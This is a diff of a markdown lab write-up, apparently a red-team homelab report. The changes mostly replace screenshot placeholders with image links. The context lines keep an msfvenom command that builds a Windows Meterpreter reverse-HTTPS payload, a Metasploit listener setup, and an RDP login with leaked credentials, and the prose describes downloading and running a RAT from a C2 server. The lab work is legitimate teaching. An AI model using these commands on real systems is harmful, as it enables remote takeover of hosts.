@@ -23,7 +23,7 @@
 msfvenom -p windows/x64/meterpreter/reverse_https LHOST=<YOUR_IP> LPORT=<YOUR_PORT> -f exe -o payload.exe
 ```
 
-&#91;SCREENSHOT: terminal output showing both payloads generated successfully\]
+<img width="418" height="225" alt="image" src="https://github.com/user-attachments/assets/a61fd483-e76e-4e0e-80d0-46952a552701" />
 
 ### 2.2 Listener Configuration
 
@@ -36,7 +36,7 @@ set LPORT YOUR_PORT
 exploit -j
 ```
 
-&#91;SCREENSHOT: listener started and waiting\]
+<img width="430" height="388" alt="image" src="https://github.com/user-attachments/assets/789165ed-f30e-4641-a311-e0fb21cbe9b2" />
 
 ### 2.3 Parameter Justifications
 
@@ -55,7 +55,7 @@ exploit -j
 
 ### 3.1 Vector Description and Premise
 
-The premise simulates an insider-threat / darknet credential-resale scenario: champuser's RDP credentials for the target workstation were obtained from a third-party breach dump circulating on a darknet marketplace (a common real-world pattern — reused or leaked passwords from an unrelated breach giving an attacker a valid foothold on a corporate host with no phishing or user interaction required). As the attacker, I purchased/obtained the leaked credentials and used them directly to authenticate over RDP, then used a native CLI download utility from an authenticated command prompt to pull the RAT binary from the C2 server and execute it — establishing the Meterpreter session as champuser without needing the user to click anything or needing a malicious document to be opened.
+The premise simulates an insider / darknet credential resale scenario: champuser's RDP credentials for the target workstation were obtained from a third party breach dump on a darknet marketplace. As the attacker, I purchased/obtained the leaked credentials and used them directly to authenticate over RDP, then used a native CLI download utility from an authenticated command prompt to pull the RAT binary from the C2 server and execute it, establishing the Meterpreter session as champuser without needing the user to click anything or needing a malicious document to be opened.
 
 ### 3.2 Deployment
 
@@ -65,7 +65,7 @@ The premise simulates an insider-threat / darknet credential-resale scenario: ch
 xfreerdp3 /u:champuser /p:<CHAMPUSER_PASSWORD> /v:<WINDOWS_10_VM_IP> /cert:ignore
 ```
 
-&#91;SCREENSHOT: RDP session connected, desktop visible as champuser\]
+<img width="842" height="528" alt="image" src="https://github.com/user-attachments/assets/a3b0ed17-cadd-4f5d-b46d-b364866b9fe9" />
 
 **CLI Download of RAT (from an elevated-looking but still standard cmd/PowerShell prompt — no GUI browsing):**
 
